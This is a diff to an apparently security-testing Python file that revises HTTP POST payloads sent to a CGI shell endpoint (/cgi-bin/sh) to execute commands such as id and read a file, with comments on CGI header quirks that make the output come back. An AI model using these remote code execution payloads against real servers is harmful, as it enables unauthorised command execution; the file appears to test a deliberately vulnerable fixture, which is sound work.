@@ -293,13 +293,14 @@ class P2Base(ServiceBase):
     # header-only observations of runs 50103365401-50136281126 were the
     # fixture's own MAX_BODY truncation; run 50230063331 proved mod_cgi
     # relays bodies once the reply fits the wire). CGI contract details the
-    # script must satisfy: it emits its own Content-Length, computed from
-    # the captured output, and a single printf emits headers AND body in
-    # one write — run 50230063331's empty-body 200s (raw_bytes=131) show
-    # that a separate printf-header + cat-body sequence races the
-    # header-scan flush on this static build.
+    # script must satisfy: a single printf emits the header block AND the
+    # body in one write, and NO script-side Content-Length — run
+    # 50247017274's raw stamps show this cgid cut the connection after
+    # ~9 body bytes under an honest script-advertised Content-Length: 37,
+    # so the served header is Content-Type (the CGI minimum) and the body
+    # streams to EOF.
     _sh_payload = (b'o=$(cat /etc/sovereign-image);'
-                   b'printf "Content-Length: ${#o}\r\n\r\n"$o')
+                   b'printf "Content-Type: text/plain\r\n\r\n"$o')
     probe = (b"POST /cgi-bin/sh HTTP/1.0\r\nContent-Length: "
              + str(len(_sh_payload)).encode() + b"\r\n\r\n" + _sh_payload)
     probe_want = MARKER_LINE
@@ -358,7 +359,7 @@ class P2VulnerableTests(P2Base):
             self.assertEqual(status, b"HTTP/1.1 500 Internal Server Error",
                              "the header-less write leg must hit the CGI "
                              "contract rejection, not any other error")
-            payload = (b'o=$(id);printf "Content-Length: ${#o}\r\n\r\n"$o')
+            payload = (b'o=$(id);printf "Content-Type: text/plain\r\n\r\n"$o')
             body = (b"POST " + P2_SH + b" HTTP/1.0\r\nContent-Length: "
                     + str(len(payload)).encode() + b"\r\n\r\n" + payload)
             status, reply = self.exploit(instance, bounded("P2 RCE read", body))
